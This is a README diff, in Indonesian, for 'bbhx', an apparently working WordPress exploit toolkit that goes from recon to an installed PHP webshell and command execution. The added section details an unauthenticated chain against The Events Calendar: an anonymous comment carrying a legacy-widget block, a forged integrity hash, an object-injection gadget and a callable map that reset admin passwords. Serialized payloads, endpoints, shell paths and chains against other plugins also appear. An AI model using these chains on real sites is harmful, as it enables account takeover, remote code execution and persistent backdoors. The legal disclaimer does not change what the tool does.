@@ -1,11 +1,11 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.4.0`
-**Bahasa:** PHP 8.1+ (single file, CLI)
+**Versi:** `2.5.0`
+**Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.2 (lab lokal)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command
 
-`bbhx` itu tool CLI **satu file** (`bbhx.php`) buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP kecil (`?bbhx=<command>`) → eksekusi command di server.
+`bbhx` itu tool CLI buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP kecil (`?bbhx=<command>`) → eksekusi command di server. Sejak **v2.5.0** kodenya di-split: `bbhx.php` cuma entry point (args + dispatch), logic-nya pecah jadi module-module di folder `lib/` biar gak pusing baca satu file raksasa.
 
 > ⚠️ **Disclaimer legal**
 > Tool ini cuma buat **edukasi** dan **pengujian ke sistem yang lo punya sendiri atau yang lo punya izin tertulis buat dites** (lab lokal, CTF, bug bounty dengan scope jelas, atau engagement pentest resmi).
@@ -23,7 +23,41 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.4.0 (rilis terakhir) — modul ACF Extended (CVE-2025-13486)
+### v2.5.0 (rilis terakhir) — split code ke `lib/` + modul The Events Calendar (CVE-2026-78006 / CVE-2026-78159)
+
+- **Refactor: `bbhx.php` di-split** (monolith 2567 baris → entry 166 baris + 11 file di `lib/`). Perilaku **identik** (selftest 20 cek hijau sebelum/sesudah). Struktur baru:
+
+  | File | Isi |
+  |---|---|
+  | `bbhx.php` | entry: globals + `require lib/*.php` + parse args + dispatch |
+  | `lib/core.php` | helper, output berwarna, class `Http`, state/verify, page helper (`bbhx_fetch_page`, `bbhx_page_urls`) |
+  | `lib/shell.php` | payload webshell + builder zip (plugin/revslider) + editor snippet |
+  | `lib/recon.php` | recon WP (plugin/theme/user/uploads) + `vuln_db` + `vuln_hits` + probe |
+  | `lib/auth.php` | brute login (xmlrpc multicall / wp-login) + `wp_login` |
+  | `lib/mod-basic.php` | modul unauth: wp-file-manager (elFinder), wp-symposium, simple-file-list, revslider |
+  | `lib/mod-pe.php` | modul unauth: PRO Elements / Elementor Pro (CVE-2026-32475) |
+  | `lib/mod-forms.php` | modul unauth: Forminator (CVE-2026-15748), Ninja Forms File Uploads (CVE-2026-0740), ACF Extended (CVE-2025-13486) |
+  | `lib/mod-tec.php` | **modul unauth baru: The Events Calendar (CVE-2026-78006/78159)** |
+  | `lib/login.php` | strategi pasca-login: REST media, plugin zip, theme/plugin editor |
+  | `lib/acquire.php` | orchestrator `acquire_shell()` |
+  | `lib/commands.php` | action CLI: scan/vuln/enum/brute/shell/cmd/exploit/selftest |
+
+  Semua function tetap global; `bbhx.php` me-require semua module dulu baru main. Gak butuh Composer — cukup clone repo (atau copy `bbhx.php` + `lib/`) terus `php bbhx.php ...`.
+
+- **Modul unauth baru** buat `the-events-calendar` ≤ 6.17.3 — **dua rantai** sama-sama tanpa login, sama-sama nyampe ke `wp_update_user` (reset password admin), terus akun itu dipakai di tahap login + pasang shell:
+  - **Syarat**: plugin aktif, ada **halaman event** (post `tribe_events` single, V2 template) yang **komentarnya aktif & ke-render** (`showComments`), dan theme classic (block theme yang ngambil alih template biasanya gak ngeloop `do_blocks()` atas komentar).
+  - **Delivery**: komentar anonymous isinya block `wp:legacy-widget` (`idBase: tribe-widget-events-list`) + `instance.encoded = base64(serialize(payload))`. POST ke `wp-comments-post.php` → WP redirect ke **moderation-preview URL** (`?unapproved=N&moderation-hash=..`) → komentar pending kita ke-render tanpa approve. Template V2 TEC nge-`do_blocks()` atas HTML komentar, dan `enable_rendering_widget_copied()` nge-**forge `wp_hash` integrity** → core legacy-widget mau `unserialize()` instance kita.
+  - **Rantai A — object injection (CVE-2026-78006)**: payload = `a:2:{i:0;<gadget>i:1;X}` (ekor invalid biar `is_safe_widget_instance()` balikin `false` → guard lolos, tapi magic method `__unserialize()` tetep kepanggit saat core unserialize beneran). Gadget = `Tribe\Events\Collections\Lazy_Post_Collection` → `custom_unserialize()` → `array_map($callback, $ids)`; bbhx isi `callback = wp_update_user`, `ids = [['ID'=>1..3,'user_pass'=><pass random>]]` → password admin di-reset ke password yang **lo tau**.
+  - **Rantai B — callable "classes" map (CVE-2026-78159)**: payload plain-array `a:1:{s:7:"classes";a:3:{...}}` (lolos guard jujur) → `Element_Classes::parse_array()` manggil value yang `is_callable()` → `wp_update_user(['ID'=>true,'user_pass'=>true])` → password admin jadi **"1"**. Rantai B butuh widget query kosong biar sub-template `messages.php` ke-load → tool naruh `&tribe_paged=99` di preview URL.
+  - **Verifikasi**: `wp_login()` pakai password hasil reset (rantai A: pass random; rantai B: `1`). Rantai A dicoba dulu; kalau gagal (mis. gadget dibatasi) baru rantai B. Tipe shell dikasih label `[admin di-reset via the-events-calendar]`.
+  - **Versi ≥ 6.17.3.1**: `6.17.3.1+` = callable/gadget dibatasi (cuma Closure & callback `get_post dkk`), `6.17.4.1+` = guard-nya beneran ditambal → modul warning "udah ditambal" + skip. Versi ≥ 6.17.4 technically masih kena object-injection guard-bypass (78006) tapi gadget/callback-nya udah dibatasi, jadi gak ada jalur RCE buat tool.
+  - **Gotcha yang ketemu di lab**: preview URL dari redirect mengandung fragment `#comment-N` — kalau `&tribe_paged=99` di-append mentah-mentah, dia nyangkut di fragment & diabaikan WP → `messages.php` gak ke-load → rantai B gagal. Fix: strip fragment dulu (`tec_render_preview()`).
+
+- `vuln_db()` nambah `the-events-calendar` max `6.17.3` (CVE-2026-78006, tipe `Comment -> Admin/RCE`); `probe_plugin_files()` nambah `the-events-calendar.php`.
+- `acquire_shell()`: blok `the-events-calendar` (setelah acf-extended, sebelum login) — kredensial admin hasil reset digabung ke antrian login (`$combos`) alongside acf-extended.
+- `selftest` nambah 2 cek: matching versi `the-events-calendar` (6.17.3 kena; 6.17.3.1/6.17.4.1 aman) dan builder `tec_widget_instance()` (gadget object ekor-invalid + callable plain-array). Total jadi **20 cek**.
+
+### v2.4.0 — modul ACF Extended (CVE-2025-13486)
 
 - **Modul unauth baru** buat `acf-extended` 0.9.0.5 – 0.9.1.1 (butuh plugin aktif + ACF Pro, dan **halaman yang nge-render form ACF Extended**):
   - Step 1: cari halaman yang bocorin nonce (`bbhx_page_urls()`: home, REST `pages`/`posts`, fallback link homepage + sitemap; maks 60 URL) → `GET` → ambil `nonce` + `acf_version` dari inline script `acf.data = {...}` (`"nonce":"<hex>","acf_version":"X.Y.Z"`). Nonce `acf_nonce` ini sama buat semua visitor anonim (uid 0, valid 12–24 jam), jadi gak perlu cookie/login.
@@ -125,7 +159,7 @@ php -m | findstr /i "curl openssl zip simplexml"    # Windows CMD
 
 ## Instalasi
 
-Tool ini **gak butuh Composer / dependency eksternal** — cukup satu file PHP.
+Tool ini **gak butuh Composer / dependency eksternal** — PHP CLI + extension bawaan. Sejak v2.5.0=struktur multi-file: `bbhx.php` (entry) + folder `lib/` (module-module). **Jangan cuma copy `bbhx.php`** — folder `lib/` harus ikut.
 
 ```bash
 git clone https://github.com/pratomobowo/bbh-xproject.git bbhx
@@ -133,7 +167,7 @@ cd bbhx
 php bbhx.php --help
 ```
 
-Atau copy `bbhx.php` ke folder mana aja lalu jalanin `php bbhx.php ...`.
+Atau copy **seluruh folder repo** (`bbhx.php` + `lib/`) ke mana aja lalu jalanin `php bbhx.php ...` dari dalem folder itu.
 
 Sebelum dipakai di target beneran, cek tool-nya sehat:
 
@@ -274,7 +308,8 @@ php bbhx.php selftest
    2. **elFinder unauth (wp-file-manager ≤ 6.8, CVE-2020-25213)** — `cmd=open` ke `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` buat dapet `cwd.hash` + `cwd.url`, lalu `cmd=upload` ke root volume (`lib/files/`). Fallback bikin subfolder `bbhx` via `cmd=mkdir`.
    3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26. Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
    3b. **ACF Extended ≤ 0.9.1.1 (CVE-2025-13486)** — cari halaman yang bocorin nonce `acf.data` → `POST admin-ajax.php` `form[render]=wp_insert_user` → **bikin user administrator baru** tanpa login. Kredensialnya dipakai di tahap login berikutnya (jadi bukan shell langsung).
-   4. **Login** (kredensial `-U/-P` atau akun admin hasil ACF Extended), lalu coba berurutan:
+   3c. **The Events Calendar ≤ 6.17.3 (CVE-2026-78006/78159)** — komentar anonymous di halaman event isinya block `wp:legacy-widget` → moderation-preview → `do_blocks()` + forged `wp_hash` → gadget `Lazy_Post_Collection` (`array_map('wp_update_user', ...)`) / callable `classes` map → **reset password admin** tanpa login. Kredensialnya (admin + password hasil reset) dipakai di tahap login berikutnya.
+   4. **Login** (kredensial `-U/-P` atau akun admin hasil ACF Extended / The Events Calendar), lalu coba berurutan:
       - **REST media upload** — `POST /?rest_route=/wp/v2/media` + `X-WP-Nonce` (normalnya ditolak WP karena mime `.php` gak diizinkan; tetap dicoba kalau-kalau ada filter mime).
       - **Plugin zip upload** — zip plugin `bbhxshell` lewat `plugin-install.php?tab=upload` → `update.php?action=upload-plugin` → shell di `wp-content/plugins/bbhxshell/bbhxshell.php`.
       - **Theme editor** — `theme-editor.php`: inject snippet shell setelah `<?php`. **Tema non-aktif dicoba dulu** (lebih aman + gak kena loopback check WP).
@@ -286,7 +321,7 @@ php bbhx.php selftest
 
 ## Modul unauth (tanpa kredensial)
 
-Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat shell diverifikasi `?bbhx=echo BBHX_OK`. Pengecualian: `acf-extended` gak upload shell langsung — dia bikin akun administrator baru dulu (auth bypass), lalu akun itu dipakai di tahap login + pasang shell.
+Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat shell diverifikasi `?bbhx=echo BBHX_OK`. Pengecualian: `acf-extended` dan `the-events-calendar` gak upload shell langsung — dua-duanya **bikin/reset akun administrator** dulu (auth bypass), lalu akun itu dipakai di tahap login + pasang shell.
 
 | Plugin | Rentan | CVE | Endpoint | Shell mendarat di |
 |---|---|---|---|---|
@@ -299,6 +334,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `forminator` | ≤ 1.56.1 | CVE-2026-15748 | `wp-admin/admin-ajax.php` → `action=forminator_submit_form_custom-forms`, forged record di field Select (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) + upload payload | `wp-content/uploads/forminator/<form_id>_<wp_hash>/uploads/<random12>-<shell>.php` (URL dicari via REST media) |
 | `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | `wp-admin/admin-ajax.php` → `action=nf_fu_get_new_nonce` (field_id random) lalu `action=nf_fu_upload` multipart file `image.jpg` + parameter `image_jpg=<nama tujuan>` | ≤ 3.3.24: `wp-content/<shell>.php` (traversal `../../../`); 3.3.25/3.3.26: `wp-content/uploads/ninja-forms/tmp/<shell>.phtml` / `.pht` |
 | `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | halaman form ACF → nonce `acf.data` → `wp-admin/admin-ajax.php` `action=acfe/form/render_form_ajax`, `form[render]=wp_insert_user` + `form[user_login/user_email/user_pass/role]` | **bukan shell:** bikin user administrator `bbhx_<hex>`; login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
+| `the-events-calendar` | ≤ 6.17.3 | CVE-2026-78006 / 78159 | komentar di halaman event → block `wp:legacy-widget` (`idBase: tribe-widget-events-list`) → `wp-comments-post.php` → moderation-preview → gadget `Lazy_Post_Collection::__unserialize` (`array_map(callback, ids)`) / callable `classes` map → `wp_update_user` | **bukan shell:** reset password admin (ID 1–3) → login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
 
 ### Catatan per modul
 
@@ -345,7 +381,16 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
   - **Versi ≥ 0.9.2**: `prepare_form()` udah gak manggil callable dari input; modul langsung warning "sudah ditambal" + skip. Kalau versi gak kebaca / readme dipalsuin, request tetap dikirim, plugin patched balas **HTTP 400 body `0`**, login gagal, modul lapor jujur.
   - **Efek samping**: bikin akun admin baru tiap run (username random `bbhx_<6hex>`) — gak disimpan di state; hapus manual setelah selesai (`wp user delete <login>` / Users di wp-admin). Setelah login, shell didapat lewat plugin zip upload (`wp-content/plugins/bbhxshell/bbhxshell.php`, halaman Plugins → `bbhxshell` kelihatan; hapus foldernya buat bersih-bersih).
   - **Batasan**: kalau halaman form gak ada di daftar URL yang dipindai (REST dibatasi, gak ada link/sitemap) atau form-nya cuma di halaman yang butuh login, nonce gak ketemu → modul gagal jujur. Kalau plugin aktif tapi ACF Pro gak ada, ACF Extended sendiri gak load (gak ada handler AJAX) → nonce juga gak bakal muncul.
-- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
+- **the-events-calendar (CVE-2026-78006 / CVE-2026-78159)** — modul unauth untuk The Events Calendar ≤ 6.17.3:
+  - **Syarat target**: plugin `the-events-calendar` **aktif**, versi ≤ 6.17.3, ada **post `tribe_events` (single event) yang komentarnya aktif & ke-render**, dan option TEC `showComments` ("Show comments on event pages") nyala. Template yang dipakai harus **V2 single-event** (`Template_Bootstrap::get_v1_single_event_html()`) yang nge-`ob_start()` seluruh halaman terus `do_blocks()` — jadi **theme classic**; block theme yang ngambil alih `template_include` (`tec_is_full_site_editor()`) biasanya gak ngeloop `do_blocks()` atas HTML komentar → rantai gak nyala.
+  - **Delivery**: `tec_find_event()` nyari kandidat URL (REST `/wp/v2/tribe_events` + `bbhx_page_urls()`: home, sitemap, link internal), GET tiap kandidat, cari yang punya `comment_post_ID` + textarea `comment` + penanda V2 TEC (`tribe-events-single-event-description` / body class `single-tribe_events` / `tribe-events-pg-template`). Terus `POST /wp-comments-post.php` (`author`, `email`, `comment` = block markup, `comment_post_ID`, `comment_parent=0`) **tanpa login**.
+  - **Moderation preview**: komentar held → WP redirect ke `get_comment_link()` + `?unapproved=N&moderation-hash=<wp_hash(comment_date_gmt)>` + `#comment-N`. URL ini yang bikin komentar pending ke-render tanpa approve. `tec_post_comment()` pakai `FOLLOWLOCATION` → `url` hasil = preview URL; `tec_render_preview()` **strip fragment `#comment-N` dulu** baru naruh `&tribe_paged=99` (kalau enggak, `tribe_paged` nyangkut di fragment & diabaikan → widget query gak kosong → `messages.php` gak ke-load → rantai B gagal).
+  - **Integrity bypass**: block `wp:legacy-widget` dengan `idBase` diawali `tribe-widget-` → filter TEC `enable_rendering_widget_copied()` (hook `render_block_data`) base64-decode `instance.encoded`, cek `is_safe_widget_instance()`, terus **timpa `instance.hash` pakai `wp_hash()` yang valid** → guard integrity core legacy-widget lolos → core `unserialize()` instance kita.
+  - **Rantai A (object injection, CVE-2026-78006)**: `is_safe_widget_instance()` manggil `@unserialize($s, ['allowed_classes'=>false])` terus `contains_object()`. Payload `a:2:{i:0;<gadget>i:1;X}` (ekor `X` invalid) bikin pre-parse balikin `false` → `contains_object(false)` = false → guard lolos. Saat core `unserialize()` beneran, objek `Tribe\Events\Collections\Lazy_Post_Collection` ke-bangun → `Collection_Trait::__unserialize()` → `custom_unserialize()` → `array_map($unserialized['callback'], $unserialized['ids'])`. bbhx isi `callback='wp_update_user'`, `ids=[['ID'=>1..3,'user_pass'=><pass>]]` → `array_map` manggil `wp_update_user` per id → **password admin di-reset ke pass yang lo tau**. (Gadget callback bebas cuma jalan ≤ 6.17.3; 6.17.3.1+ `custom_unserialize()` membatasi callback ke `get_post`/`tribe_get_organizer_object`/`tribe_get_venue_object`.)
+  - **Rantai B (callable, CVE-2026-78159)**: payload plain-array `a:1:{s:7:"classes";a:3:{s:2:"ID";b:1;s:9:"user_pass";b:1;s:2:"zz";s:14:"wp_update_user";}}` lolos guard jujur (memang gak ada objek). Widget ke-render → `setup_arguments()` merge instance → template engine `extract()` → variable `$classes` → sub-template `messages.php` ngambil `$classes` (digabung default) → `tec_classes()` → `Element_Classes::parse_array()` → value string yang `is_callable()` **dipanggil** dengan `$this->results` → `wp_update_user(['ID'=>true,'user_pass'=>true])` → password admin jadi **"1"**. Butuh `messages.php` ke-load = widget query harus kosong → makanya `&tribe_paged=99` (page 99 → "no upcoming events"). (≤ 6.17.3 string callable dipanggil; 6.17.3.1+ cuma `Closure`.)
+  - **Verifikasi & efek samping**: bukti sukses = `wp_login()` pakai password hasil reset (rantai A: pass random `Bbhx!<8hex>aA1`; rantai B: `1`) terhadap kandidat user dari recon + `admin`. Rantai A dicoba dulu, kalau gagal baru rantai B. Setelah login, shell lewat plugin zip upload (`wp-content/plugins/bbhxshell/bbhxshell.php`); tipe shell dilabel `[admin di-reset via the-events-calendar]`. Efek samping: **password user ID 1–3 di-reset** (rantai A) — catet kalau ada admin lain di situ. Komentar bbhx(n) nempel di post event (hapus manual kalau mau bersih).
+  - **Versi ≥ 6.17.3.1**: `knownPatched` (versi > 6.17.3) → warning "udah ditambal" + skip, gak ada komentar diposting. (6.17.3.1–6.17.4: guard-bypass 78006 masih ada tapi gadget/callback dibatasi; 6.17.4.1+: `get_safe_widget_instance()` re-serialize → beneran ditambal.)
+- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended`, `the-events-calendar` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
 
 ### Hasil tes lab lokal
 
@@ -367,6 +412,9 @@ Lab: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **ta
 | `acf-extended` | 0.9.1.1 (aktif) | zip wp.org `acf-extended.0.9.1.1` + ACF free 6.8.13.1 + mu-plugin emulasi ACF PRO (lihat catatan) | `vuln` hit CVE-2025-13486; halaman lab `?page_id=22` (`[acfe_form name="labform"]`) bocorin `nonce`+`acf_version`; `shell` **tanpa `-U/-P`** → akun admin baru `bbhx_<hex>` dibuat, login OK, `plugin zip upload` → `wp-content/plugins/bbhxshell/bbhxshell.php` (tipe `[admin baru via acf-extended]`), `cmd` → `BBHX_CMD_OK` |
 | `acf-extended` | 0.9.2 (aktif, patched) | zip wp.org `acf-extended.0.9.2` | enum baca 0.9.2 → warning "sudah ditambal" + skip, gak ada akun dibuat; readme dipalsuin jadi 0.9.1.1 (paksa coba exploit) → request dikirim, AJAX balas HTTP 400 body `0`, login gagal, output jujur `akun admin gagal dibuat/di-login`, gak ada user baru |
 | `acf-extended` | 0.9.1.1 tanpa halaman form | halaman form diganti teks biasa (`?page_id=22`) | `shell` → warning `nonce acf_nonce gak ketemu di halaman mana pun`, gagal jujur, gak ada akun dibuat |
+| `the-events-calendar` | 6.17.3 (aktif) | zip wp.org `the-events-calendar.6.17.3` + theme **Twenty Twenty-One (classic)** + post event `?tribe_events=bbhx-lab-event` (komentar open, `showComments=yes`, row `wp_tec_occurrences` disuntik via lab) | `vuln` hit CVE-2026-78006; `shell` **tanpa `-U/-P`** → **rantai A**: gadget `Lazy_Post_Collection` → `array_map('wp_update_user', ...)` reset password admin → login OK → `plugin zip upload` → `wp-content/plugins/bbhxshell/bbhxshell.php` (tipe `[admin di-reset via the-events-calendar]`), `cmd` → `BBHX_CMD_OK` |
+| `the-events-calendar` | 6.17.3 (gadget diblok) | plugin sama + `custom_unserialize()` dipaksa `return null` di lab (mimik pembatasan 6.17.3.1+) | `shell` → rantai A gagal (gadget diblok, login pass random gagal) → **rantai B**: callable `classes` map → `Element_Classes::parse_array()` → `wp_update_user` → password admin jadi `1` → login OK → shell; `cmd` jalan |
+| `the-events-calendar` | 6.17.4.1 (dipalsuin patched) | plugin 6.17.3 + `Stable tag` readme diganti `6.17.4.1` | enum baca 6.17.4.1 → warning "udah ditambal" + skip, gak ada komentar diposting, `shell belum dapat` (jujur, gak ngaku) |
 
 Catatan jujur soal tes:
 
@@ -376,6 +424,12 @@ Catatan jujur soal tes:
 - `forminator` di lab = plugin asli dari zip (1.56.1 & 1.56.2), gak disuntik patch. Form lab dibikin lewat `wp-cli eval-file` (form custom + halaman shortcode `[forminator_form id="..."]`); versi 1.56.1 zip nulis `Stable tag: 1.56.0` di readme tapi changelog teratas `= 1.56.1`, jadi enum ambil changelog. Eksekusi shell di lab jalan karena `php -S` abaikan `.htaccess` Forminator; di Apache `.htaccess` itu bakal matiin PHP di folder uploads (lihat catatan modul).
 - `ninja-forms-uploads` itu plugin premium (gak ada di downloads.wordpress.org; zip 3.3.24/3.3.26 gak tersedia gratis). Di lab dipakai **plugin asli 3.3.37** (ninja-forms inti 3.16.4) yang `get_new_nonce()`, `_validate()`, dan `_process()`-nya dipatch di lab balik ke logika rentan sesuai blog Lexfo/Ambionics: varian **3.3.24** (temp-name mentah + traversal, tanpa cek konten/ekstensi tujuan) dan varian **3.3.26** (`sanitize_file_name` + blacklist 40 ekstensi, tanpa whitelist), plus `Stable tag` readme disamain biar enum baca versi yang diemulasi. Jadi **bukan zip 3.3.24/3.3.26 asli** — yang dites adalah alur exploit terhadap logika rentan yang direkonstruksi dari blog; versi 3.3.37 asli dites terpisah dan beneran nolak (warning "sudah ditambal"). Vektor `.phtml` (3.3.25) belum dites lab terpisah, cuma ikut tabel blog. Di `php -S`, `.pht` gak dieksekusi (cuma `.php`), jadi tes 3.3.26 berhenti di "file ke-upload tapi tidak dieksekusi" — itu memang perilaku yang diharapkan dari laporan jujur tool.
 - `acf-extended` di lab = **plugin asli 0.9.1.1 & 0.9.2 dari downloads.wordpress.org** (gak dipatch). Tapi ACF Extended butuh **ACF Pro**, sedangkan yang ada di lab cuma **ACF free 6.8.13.1** (gak ada folder `pro/`). Supaya ACF Extended mau load, lab pakai mu-plugin `wp-content/mu-plugins/00-acf-pro-emu.php` yang (1) `define('ACF_PRO', true)` dan (2) daftarin 4 field type Pro yang dipanggil ACF Extended saat init (`clone`, `repeater`, `flexible_content`, `gallery`) sebagai stub minimal (`acf_field` kosong). Jadi **bukan ACF Pro asli** — yang dites adalah plugin ACF Extended asli (kode rentan `prepare_form()` + handler AJAX-nya) di atas stub Pro. Alur exploit yang dipakai (`acf_enqueue_scripts` → `acf.data.nonce` → `render_form_ajax` → `prepare_form` → `wp_insert_user`) gak nyentuh field type Pro; stub cuma biar file-file ACF Extended selesai di-include. Halaman form lab = page ID 22 dengan shortcode `[acfe_form name="labform"]` (gak perlu bikin post `acfe-form`). Tes negatif: (a) 0.9.2 asli → skip by versi; (b) 0.9.2 asli + readme dipalsuin `0.9.1.1` → request tetap dikirim, balasan HTTP 400 `0`, login gagal; (c) 0.9.1.1 tanpa halaman form → nonce gak ketemu. Belum dites: widget Gutenberg form ACF Extended, `[acf_form]` ACF core, situs dengan ACF Pro asli.
+- `the-events-calendar` di lab = **plugin asli 6.17.3 dari downloads.wordpress.org** (gak dipatch). Beberapa catatan jujur:
+  - **Theme**: lab switching ke **Twenty Twenty-One (classic)**. Theme default lab sebelumnya (`ipsum`, block theme) ngambil alih `template_include` (`tec_is_full_site_editor()` → `wp_is_block_theme()`) jadi template V2 TEC gak kepakai & `do_blocks()` atas HTML komentar gak kejadian → rantai mati. Jadi **rantai ini butuh theme classic** (atau theme yang gak ngambil alih template event).
+  - **Post event**: dibikin via `wp post create --post_type=tribe_events`, TAPI TEC 6.17.x pakai **custom tables** (`wp_tec_occurrences`) — `wp post create` bypass repository TEC jadi gak ada row occurrence → query event = 0 → single event 404. Lab nyuntik row `wp_tec_occurrences` manual (`post_id=30`, start/end date) + meta `_EventStartDate dkk` + `comment_status=open`, terus `tribe_update_option('showComments','yes')`. Jadi **bukan** event yang dibuat lewat admin/REST beneran.
+  - **Rantai A vs B**: di 6.17.3 gadget callback bebas → rantai A selalu menang (dicoba dulu). Rantai B baru keliatan kalau rantai A digagalkan — lab **memblok gadget** (`custom_unserialize()` → `return null`, mimik pembatasan 6.17.3.1+) buat maksa rantai B nembak. Keduanya terbukti masing-masing ngirim `wp_update_user`.
+  - **Bug fragment**: preview URL dari redirect mengandung `#comment-N`; `&tribe_paged=99` yang di-append mentah-mentah nyangkut di fragment (diabaikan WP) → rantai B gagal di run pertama. Fixed di `tec_render_preview()` (strip fragment dulu). Ini ketemu gara-gara tes lab, bukan dari dokumen.
+  - **Belum dites**: plugin 6.17.4/6.17.4.1 asli (cuma readme dipalsuin 6.17.4.1 buat jalur skip), event URL dengan pretty permalink (`/event/<slug>/`), situs multi-admin (rantai A reset ID 1–3), & komentar yang langsung di-approve (lab pakai held + moderation preview).
 
 ### Hasil tes target asli (usbypkp.ac.id)
 
@@ -408,7 +462,7 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 
 ```json
 {
-  "tool": { "name": "bbhx", "version": "2.4.0" },
+  "tool": { "name": "bbhx", "version": "2.5.0" },
   "target": "http://127.0.0.1:8080",
   "shell": {
     "url": "http://127.0.0.1:8080/wp-content/uploads/elementor/forms/6b35102e27264.php",
@@ -470,6 +524,11 @@ rm -f /tmp/bbhx_*
   - **Timing brute-force itu berat**: nama file `<uniqid>.php` gak bisa dikontrol, jadi ditebak lewat probe (default sampai 150k probe / 180 dtk). Di lab ~8 dtk; di target remote bisa 1–3 menit. Kalau gagal, naikkan `--pe-max` / `--pe-time` atau turunkan `--pe-conc`.
   - File shell **tinggal di server** (gak dihapus) — hapus manual lewat FTP/SSH kalau mau bersih.
   - Butuh `CURLStringFile` (PHP **8.1+**) buat part file kosong; kalau gak ada, modul skip dengan pesan jelas.
+- **the-events-calendar (CVE-2026-78006/78159)**:
+  - Butuh **≤ 6.17.3** buat jalur RCE-nya. `6.17.3.1+` = callable/gadget dibatasi (cuma `Closure` & callback `get_post dkk`), `6.17.4.1+` = guard ditambal beneran → modul warning + skip. (6.17.3.1–6.17.4 technically masih kena object-injection guard-bypass, tapi gak ada jalur eksekusi buat tool.)
+  - Butuh **halaman event** (`tribe_events` single) yang **komentarnya aktif & ke-render** + option TEC `showComments` nyala + **theme classic** (V2 template yang `do_blocks()` atas HTML komentar). Block theme yang ngambil alih template event → rantai mati.
+  - **Efek samping rantai A**: password **user ID 1–3 di-reset** ke password random (biar bisa login). Kalau situs punya beberapa admin di ID itu, password mereka ikut ganti — catet/balikin kalau perlu.
+  - Delivery lewat **komentar** (bukan upload file) → komentar `bbhx-<token>` nempel di post event; hapus manual kalau mau bersih.
 - **Shell bisa ketinggalan di server** kalau verifikasi gagal (mis. zip revslider udah ekstrak tapi koneksi putus) — selalu bersih-bersih manual setelah tes.
 - **`brute` tanpa `-P`** pakai daftar password umum bawaan; tanpa `-U` pakai user `admin`.
 - **JSON mode**: kalau `shell` / `exploit` gagal total, tool langsung exit 1 tanpa output JSON (record `shell: null` gak sempat dicetak). Kalau sukses, stdout cuma JSON valid.
@@ -490,13 +549,14 @@ rm -f /tmp/bbhx_*
   - `wp-content/uploads/forminator/<form_id>_<hash>/uploads/*.php` + file dummy `*.png` (hasil exploit Forminator; di WordPress asli file ini juga muncul sebagai attachment Media, hapus lewat Media Library / `wp post delete <id> --force` biar bersih)
   - `wp-content/<shell>.php` (hasil traversal Ninja Forms File Uploads ≤ 3.3.24) atau `wp-content/uploads/ninja-forms/tmp/<shell>.pht` / `.phtml` / `.php` + folder `wp-content/uploads/ninja-forms/` (hasil NFU ≤ 3.3.26; kalau folder tmp gak dipakai form lain, hapus aja sekalian, tapi `.htaccess`-nya dibikin ulang plugin kalo upload lagi)
 - Akun admin yang dibikin modul ACF Extended (`bbhx_<6hex>`, role administrator): hapus lewat `php wp-cli.phar user delete <login>` atau wp-admin → Users (plus konten yang sempat dibuat akun itu kalau ada).
+- Modul The Events Calendar: (a) **password admin ID 1–3 ke-reset** (rantai A) — balikin kalau perlu; (b) **komentar `bbhx-<token>`** nempel di post event yang dipake delivery — hapus lewat `wp comment delete <id> --force` / Comments di wp-admin kalau mau bersih.
